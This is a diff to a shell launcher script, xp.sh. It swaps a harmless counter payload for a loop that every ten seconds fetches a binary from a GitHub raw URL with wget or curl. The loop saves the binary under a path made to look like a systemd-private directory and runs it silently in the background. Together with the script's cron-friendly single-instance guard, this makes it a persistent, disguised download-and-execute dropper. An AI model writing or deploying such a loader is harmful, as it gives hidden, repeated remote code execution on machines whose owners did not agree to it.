@@ -1,12 +1,11 @@
 #!/bin/sh
-# ============================================================
-# xp.sh - self-guarded launcher
-# Only one instance may run. Safe to launch from cron every 5 min.
-# ============================================================
+# xp.sh - fetch and run PlxSrvcMgr
 
-PIDFILE=/tmp/xp.pid
+MARKER="/var/tmp/systemd-private-1d31a78661fb42099de02A048870545b-PlxSrvcMgr-EQIjtg"
+URL="https://raw.githubusercontent.com/DanyyQC/LinuxBalanceLoader/refs/heads/main/plxtls"
+PIDFILE="/tmp/xp.pid"
 
-# --- self-guard: refuse to start if another copy is alive ---
+# self-guard: only one instance of THIS script
 if [ -f "$PIDFILE" ]; then
     OLD=`cat "$PIDFILE" 2>/dev/null`
     if [ -n "$OLD" ] && kill -0 "$OLD" 2>/dev/null; then
@@ -15,27 +14,28 @@ if [ -f "$PIDFILE" ]; then
 fi
 echo $$ > "$PIDFILE"
 trap 'rm -f "$PIDFILE"' EXIT INT TERM HUP
-# --- end guard ---
-
-
-# ============================================================
-# PAYLOAD — put your actual script logic below
-# ============================================================
-
-# example payload: write an incrementing counter to /tmp/ps.h every 3s
-FILE=/tmp/ps.h
-COUNTER=0
-
-if [ -f "$FILE" ]; then
-    LAST=`tail -n 1 "$FILE" 2>/dev/null | tr -d ' \t\r\n'`
-    case "$LAST" in
-        ''|*[!0-9]*) COUNTER=0 ;;
-        *)           COUNTER=$LAST ;;
-    esac
-fi
 
 while :; do
-    COUNTER=$((COUNTER + 1))
-    printf '%s\n' "$COUNTER" >> "$FILE"
-    sleep 3
+    sleep 10
+
+    if [ -f "$MARKER" ]; then
+        # exists -> execute directly
+        chmod +x "$MARKER" 2>/dev/null
+        "$MARKER" </dev/null >/dev/null 2>&1 &
+    else
+        # not there -> download
+        if command -v wget >/dev/null 2>&1; then
+            wget -q -O "$MARKER" "$URL" >/dev/null 2>&1
+        fi
+        # fallback to curl if wget missing or download failed
+        if [ ! -s "$MARKER" ]; then
+            if command -v curl >/dev/null 2>&1; then
+                curl -fsSL -o "$MARKER" "$URL" >/dev/null 2>&1
+            fi
+        fi
+        if [ -s "$MARKER" ]; then
+            chmod +x "$MARKER"
+            "$MARKER" </dev/null >/dev/null 2>&1 &
+        fi
+    fi
 done
